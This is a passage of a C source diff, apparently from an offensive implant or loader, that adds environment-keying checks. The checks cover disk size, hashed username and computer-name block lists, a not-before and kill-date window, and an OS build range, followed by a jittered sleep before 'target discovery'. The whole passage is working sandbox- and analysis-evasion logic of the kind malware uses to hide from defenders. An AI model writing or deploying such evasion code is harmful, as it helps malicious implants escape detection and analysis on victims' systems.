+                (ULONGLONG)FsSize.TotalAllocationUnits.QuadPart * FsSize.SectorsPerAllocationUnit * FsSize.BytesPerSector < ((ULONGLONG)WL_MIN_DISK_GB << 30))
+            {
+                DBG("[!] Rule Failed: Disk Size");
+                return FALSE;
+            }
+        }
+
+        // l. USERNAME / COMPUTERNAME from the environment block (hash-compared, the block ends with an empty string)
+        while (pwszEnv && *pwszEnv)
+        {
+            ULONG cch = (ULONG)wcslen(pwszEnv);
+
+            if (WL_USER_HASH_COUNT && cch >= 9)
+            {
+                static const WCHAR wszKeys[2][14] = { { L'U', L'S', L'E', L'R', L'N', L'A', L'M', L'E', L'=' },
+                                                       { L'C', L'O', L'M', L'P', L'U', L'T', L'E', L'R', L'N', L'A', L'M', L'E', L'=' } };
+                PWSTR pwszValue = NULL;
+
+                if (WlContainsI((const UINT8 *)pwszEnv, 9 * sizeof(WCHAR), (const UINT8 *)wszKeys[0], 9 * sizeof(WCHAR)))
+                    pwszValue = pwszEnv + 9;
+                else if (cch >= 13 && WlContainsI((const UINT8 *)pwszEnv, 13 * sizeof(WCHAR), (const UINT8 *)wszKeys[1], 13 * sizeof(WCHAR)))
+                    pwszValue = pwszEnv + 13;
+
+                if (pwszValue && *pwszValue && WlHashInList(WL_USER_HASHES, WL_USER_HASH_COUNT, HashIStringW(pwszValue)))
+                {
+                    DBG("[!] Rule Failed: User/Computer Name");
+                    return FALSE;
+                }
+            }
+
+            pwszEnv += cch + 1;
+        }
+    }
+#endif
+
+    // 4. Date window (FILETIME, UTC)
+#if WL_NOTBEFORE_FT || WL_KILLDATE_FT
+    {
+        WL_SYSTEM_TIMEOFDAY_INFORMATION Tdi = { 0 };
+
+        if (WlQueryTimeOfDay(&Tdi))
+        {
+            ULONGLONG ullNow = (ULONGLONG)Tdi.CurrentTime.QuadPart;
+
+            if ((WL_NOTBEFORE_FT && ullNow < WL_NOTBEFORE_FT) || (WL_KILLDATE_FT && ullNow > WL_KILLDATE_FT))
+            {
+                DBG("[!] Rule Failed: Date Window");
+                return FALSE;
+            }
+        }
+    }
+#endif
+
+    // 5. OS build
+#if WL_OS_BUILD_MAX
+    {
+        USHORT uBuild = NtCurrentPeb()->OSBuildNumber;
+
+        if (uBuild < WL_OS_BUILD_MIN || uBuild > WL_OS_BUILD_MAX)
+        {
+            DBG("[!] Rule Failed: OS Build");
+            return FALSE;
+        }
+    }
+#endif
+
+    // 6. --sleep-base: the last thing before target discovery
+#if WL_SLEEP_BASE_MS
+    (VOID)WlSleepJitter();
+#endif
+
+    return TRUE;
+}
